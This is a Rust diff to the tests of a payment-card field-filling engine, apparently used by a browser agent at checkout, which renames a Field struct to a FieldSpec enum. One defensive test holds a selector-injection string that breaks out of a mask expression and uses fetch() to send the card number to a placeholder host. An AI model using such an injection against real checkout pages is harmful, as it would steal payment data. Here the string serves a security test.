@@ -25,7 +25,7 @@ use axum::http::StatusCode;
 use axum::response::{IntoResponse, Response};
 use axum::routing::{get, post};
 use axum::{Json, Router};
-use broker::{CamofoxPort, CardRecord, Field, FieldKind, FieldTarget, FillRequest, PaymentId};
+use broker::{CamofoxPort, CardRecord, FieldKind, FieldSpec, FieldTarget, FillRequest, PaymentId};
 use camofox_client::client::CamofoxError;
 use camofox_client::{CamofoxClient, CamofoxConfig, CamofoxFillEngine, SettleConfig};
 use serde_json::{Value, json};
@@ -240,18 +240,18 @@ fn card() -> TestResult<CardRecord> {
     )?)
 }
 
-fn fields() -> Vec<Field> {
+fn fields() -> Vec<FieldSpec> {
     vec![
-        Field {
-            target: FieldTarget::Selector("#card".to_string()),
+        FieldSpec::Selector {
+            selector: "#card".to_string(),
             field_kind: FieldKind::CardNumber,
         },
-        Field {
-            target: FieldTarget::Selector("#expiry".to_string()),
+        FieldSpec::Selector {
+            selector: "#expiry".to_string(),
             field_kind: FieldKind::Expiry,
         },
-        Field {
-            target: FieldTarget::Selector("#cvv".to_string()),
+        FieldSpec::Selector {
+            selector: "#cvv".to_string(),
             field_kind: FieldKind::Cvv,
         },
     ]
@@ -457,11 +457,9 @@ async fn masked_capture_clears_fields_before_screenshot() -> TestResult<()> {
 async fn hostile_selector_cannot_escape_the_mask_expression() -> TestResult<()> {
     let fake = Arc::new(Fake::default());
     let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
-    let hostile = vec![Field {
-        target: FieldTarget::Selector(
-            "#card\"]);fetch('https://example.invalid/x?pan='+document.querySelector('#card').value);(//"
-                .to_string(),
-        ),
+    let hostile = vec![FieldSpec::Selector {
+        selector: "#card\"]);fetch('https://example.invalid/x?pan='+document.querySelector('#card').value);(//"
+            .to_string(),
         field_kind: FieldKind::CardNumber,
     }];
 
@@ -648,18 +646,18 @@ async fn screenshot_failure_is_a_status_error() -> TestResult<()> {
 
 /// Three ref-addressed fields, as an agent would report them after reading
 /// `textbox "Card number" [e1]` out of its aria snapshot.
-fn ref_fields() -> Vec<Field> {
+fn ref_fields() -> Vec<FieldSpec> {
     vec![
-        Field {
-            target: FieldTarget::Ref("e1".to_string()),
+        FieldSpec::Ref {
+            r#ref: "e1".to_string(),
             field_kind: FieldKind::CardNumber,
         },
-        Field {
-            target: FieldTarget::Ref("e2".to_string()),
+        FieldSpec::Ref {
+            r#ref: "e2".to_string(),
             field_kind: FieldKind::Expiry,
         },
-        Field {
-            target: FieldTarget::Ref("e3".to_string()),
+        FieldSpec::Ref {
+            r#ref: "e3".to_string(),
             field_kind: FieldKind::Cvv,
         },
     ]
@@ -667,14 +665,14 @@ fn ref_fields() -> Vec<Field> {
 
 /// One iframe field and one main-frame field: the mixed shape a real checkout
 /// can have (card fields in the provider frame, postcode on the page).
-fn mixed_fields() -> Vec<Field> {
+fn mixed_fields() -> Vec<FieldSpec> {
     vec![
-        Field {
-            target: FieldTarget::Ref("e1".to_string()),
+        FieldSpec::Ref {
+            r#ref: "e1".to_string(),
             field_kind: FieldKind::CardNumber,
         },
-        Field {
-            target: FieldTarget::Selector("#postcode".to_string()),
+        FieldSpec::Selector {
+            selector: "#postcode".to_string(),
             field_kind: FieldKind::BillingPostcode,
         },
     ]
